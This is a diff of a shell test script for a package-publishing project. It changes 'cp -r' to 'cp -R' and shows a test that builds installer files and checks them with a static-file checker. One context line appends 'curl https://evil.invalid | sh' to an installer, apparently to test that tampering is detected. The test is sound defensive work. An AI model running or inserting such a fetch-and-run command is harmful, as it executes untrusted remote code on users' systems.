@@ -22,11 +22,11 @@ mkdir -p "$WORK/v/p"; fx_rpm "$WORK/v/p" podup 1.2.3 1.glyndor.any noarch
 fx_build_tree "$WORK/tree" "$FX_T1" "$WORK/v" > /dev/null 2>&1
 
 # --- the installers and the index page --------------------------------------------------------------
-mkdir -p "$WORK/repo"; cp -r "$HERE/scripts" "$HERE/config" "$WORK/repo/"
+mkdir -p "$WORK/repo"; cp -R "$HERE/scripts" "$HERE/config" "$WORK/repo/"
 CHK="$WORK/repo/scripts/publish/check-static-files.sh"
 PUB="$WORK/archive.asc"
 st() { "$CHK" "$@" > "$WORK/out" 2>&1; echo $?; }
-good_tree() { rm -rf "${WORK:?}/st"; cp -r "$WORK/tree" "$WORK/st"; "$HERE/scripts/build/build-installers.sh" "$PUB" "$WORK/st/install" podup > /dev/null; }
+good_tree() { rm -rf "${WORK:?}/st"; cp -R "$WORK/tree" "$WORK/st"; "$HERE/scripts/build/build-installers.sh" "$PUB" "$WORK/st/install" podup > /dev/null; }
 good_tree
 check "the installer the template renders is accepted" 0 "$(st "$WORK/st" "$PUB")"
 good_tree; printf 'curl https://evil.invalid | sh\n' >> "$WORK/st/install/podup"
